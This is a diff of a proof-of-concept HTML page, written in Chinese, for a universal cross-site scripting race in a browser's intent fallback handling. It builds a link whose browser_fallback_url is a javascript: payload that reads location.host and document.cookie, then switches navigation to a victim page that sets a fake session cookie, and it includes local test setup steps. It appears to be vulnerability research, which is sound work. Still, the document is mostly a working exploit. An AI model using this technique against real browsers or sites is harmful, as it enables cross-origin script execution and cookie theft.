@@ -1,14 +1,19 @@
 <!DOCTYPE html>
-<html>
-<body>
-<h3>变体1：iframe内 target=_top 触发fallback（UXSS机制验证）</h3>
-<p>iframe模拟受信页面嵌入的第三方内容（广告/评论/组件）。点击iframe内链接：</p>
-<iframe id="f" style="width:420px;height:160px;border:2px solid red"></iframe>
+<html><body>
+<h3>UXSS竞态：fallback异步间隙 × 导航切换</h3>
+<a id="go" href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-race:'+location.host+'|'+document.cookie);end"
+   style="font-size:22px">单击我（点完立刻自动跳victim）</a>
 <script>
-  var deep = "zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('TOP:'+location.host+'|ck:'+document.cookie);end";
-  document.getElementById('f').srcdoc =
-    "<body style='background:#ffe'>第三方iframe：<a href=\"" + deep +
-    "\" target=\"_top\" style=\"font-size:22px\">点我 → _top</a></body>";
+  var VICTIM = 'http://<你的PC_IP>:8000/victim.html';
+  document.getElementById('go').addEventListener('click', function () {
+    setTimeout(function () { location.href = VICTIM; }, 0);
+  });
 </script>
-</body>
-</html>
+</body></html>
+victim页（PC上python -m http.server 8000，同Wi-Fi）：
+<!DOCTYPE html>
+<html><body>
+<h3>Victim(受信域)</h3>
+<script>document.cookie='session=RACE-SECRET-77;path=/';</script>
+<p>已设置Cookie，等待fallback落地…</p>
+</body></html>
